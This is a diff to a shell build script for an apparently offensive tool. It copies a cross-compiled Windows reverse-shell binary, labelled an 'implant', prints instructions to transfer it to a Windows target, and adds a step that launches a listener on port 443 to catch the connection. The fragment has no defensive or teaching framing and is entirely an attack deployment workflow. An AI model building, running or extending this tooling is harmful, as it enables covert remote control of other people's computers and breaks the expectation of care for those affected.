@@ -39,5 +39,15 @@ python3 scrub.py
 BIN="target/x86_64-pc-windows-gnu/release/win_rev_shell_wss.exe"
 cp "$BIN" ./ers-w.exe
 chmod +x ./ers-w.exe
-echo "[+] Binary ready: ./ers-w.exe ($(du -h ./ers-w.exe | cut -f1))"
-echo "[+] Transfer to Windows target and run"
+
+IMPLANT_PATH="$(pwd)/ers-w.exe"
+echo ""
+echo "[+] ============================================"
+echo "[+] Binary ready: $IMPLANT_PATH"
+echo "[+] Size: $(du -h ./ers-w.exe | cut -f1)"
+echo "[+] ============================================"
+echo ""
+echo "[*] Starting listener on port ${PORT:-443} ..."
+echo "[*] Transfer implant to Windows target: $IMPLANT_PATH"
+echo ""
+exec python3 listener.py "${PORT:-443}"
